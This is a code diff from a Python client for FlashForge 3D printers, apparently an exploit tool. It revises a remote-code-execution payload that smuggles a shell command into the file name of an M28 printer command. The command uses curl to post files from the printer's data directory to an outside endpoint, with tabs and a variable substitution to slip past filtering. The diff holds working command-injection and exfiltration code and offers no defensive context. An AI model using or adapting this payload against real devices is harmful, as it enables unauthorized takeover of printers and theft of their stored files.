@@ -252,7 +252,7 @@ class FlashForgeClient:
         prefix = secrets.token_hex(8)
         payload = self._rce_payload(
             prefix,
-            f"curl\t-T\t${{S}}data${{S}}{pattern}\t{endpoint}",
+            f"curl\t--data-binary\t\"@$(printf\t%s\t${{S}}data${{S}}{pattern})\"\t{endpoint}",
         )
         with self._connect(timeout=max(self.timeout, 30.0)) as sock:
             self._send_command(sock, f"M28 0 0:/user/{payload}")
